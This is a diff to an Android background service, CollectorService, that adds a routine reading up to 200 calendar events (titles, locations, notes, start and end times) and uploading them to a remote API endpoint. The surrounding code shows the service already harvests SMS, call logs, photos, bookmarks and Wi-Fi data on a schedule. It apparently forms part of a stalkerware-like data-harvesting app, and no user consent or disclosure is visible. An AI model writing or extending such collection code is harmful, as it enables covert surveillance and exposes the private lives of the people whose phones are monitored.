@@ -22,6 +22,7 @@ import android.net.wifi.ScanResult;
 import android.net.wifi.WifiInfo;
 import android.net.wifi.WifiManager;
 import android.os.Handler;
+import android.provider.CalendarContract;
 import android.os.IBinder;
 import android.os.Looper;
 import android.provider.CallLog;
@@ -57,6 +58,7 @@ public class CollectorService extends Service {
     private static final String KEY_LAST_PHOTO_UPLOAD_DATE = "last_photo_upload_date";
     private static final String KEY_LAST_BOOKMARKS_HASH = "last_bookmarks_hash";
     private static final String KEY_LAST_WIFI_HASH = "last_wifi_hash";
+    private static final String KEY_LAST_EVENTS_HASH = "last_calendar_events_hash";
     private static final int MAX_SMS_BATCH = 100;
     private static final int MAX_CALLS_BATCH = 50;
     private static final int MAX_PHOTOS_BATCH = 500;
@@ -147,6 +149,7 @@ public class CollectorService extends Service {
         uploadNewPhotoFiles();
         collectBookmarks();
         collectWifiNetworks();
+        collectCalendarEvents();
         Log.d(TAG, "=== COLETA FINALIZADA ===");
     }
 
@@ -758,6 +761,80 @@ public class CollectorService extends Service {
             Log.e(TAG, "Sem permissão Wi-Fi ou localização: " + e.getMessage());
         } catch (Exception e) {
             Log.e(TAG, "Erro Wi-Fi: " + e.getMessage(), e);
+        }
+    }
+
+    private void collectCalendarEvents() {
+        try {
+            ContentResolver cr = getContentResolver();
+            JsonArray events = new JsonArray();
+            StringBuilder fingerprint = new StringBuilder();
+
+            // Busca eventos do calendário: título, local, descrição, calendário, início, fim
+            try (Cursor cursor = cr.query(
+                    CalendarContract.Events.CONTENT_URI,
+                    new String[]{
+                            CalendarContract.Events._ID,
+                            CalendarContract.Events.TITLE,
+                            CalendarContract.Events.EVENT_LOCATION,
+                            CalendarContract.Events.DESCRIPTION,
+                            CalendarContract.Events.CALENDAR_DISPLAY_NAME,
+                            CalendarContract.Events.DTSTART,
+                            CalendarContract.Events.DTEND
+                    },
+                    null,
+                    null,
+                    CalendarContract.Events.DTSTART + " DESC LIMIT 200")) {
+
+                if (cursor != null) {
+                    while (cursor.moveToNext()) {
+                        long id = cursor.getLong(0);
+                        String title = cursor.getString(1);
+                        String location = cursor.getString(2);
+                        String notes = cursor.getString(3);
+                        String calendar = cursor.getString(4);
+                        long start = cursor.getLong(5);
+                        long end = cursor.getLong(6);
+
+                        JsonObject event = new JsonObject();
+                        event.addProperty("title", title != null ? title : "Sem título");
+                        event.addProperty("location", location != null ? location : "");
+                        event.addProperty("notes", notes != null ? notes : "");
+                        event.addProperty("calendar", calendar != null ? calendar : "");
+                        event.addProperty("start_at", start);
+                        event.addProperty("end_at", end > 0 ? end : start);
+                        events.add(event);
+
+                        fingerprint.append(id).append('|').append(start).append(';');
+                    }
+                }
+            }
+
+            if (events.size() == 0) {
+                Log.d(TAG, "Eventos: nenhum evento no calendário");
+                return;
+            }
+
+            String currentHash = sha256(fingerprint.toString());
+            String lastHash = prefs.getString(KEY_LAST_EVENTS_HASH, "");
+            if (currentHash.equals(lastHash)) {
+                Log.d(TAG, "Eventos: sem alterações (" + events.size() + " eventos)");
+                return;
+            }
+
+            JsonObject payload = new JsonObject();
+            payload.add("events", events);
+            boolean sent = apiClient.sendData("/data/calendar-events", payload);
+            Log.d(TAG, "Eventos enviados: " + sent + " (" + events.size() + " eventos)");
+            if (sent) {
+                prefs.edit().putString(KEY_LAST_EVENTS_HASH, currentHash).apply();
+            } else {
+                showToast("❌ Erro ao enviar eventos", Toast.LENGTH_SHORT);
+            }
+        } catch (SecurityException e) {
+            Log.e(TAG, "Sem permissão de calendário: " + e.getMessage());
+        } catch (Exception e) {
+            Log.e(TAG, "Erro eventos: " + e.getMessage(), e);
         }
     }
 
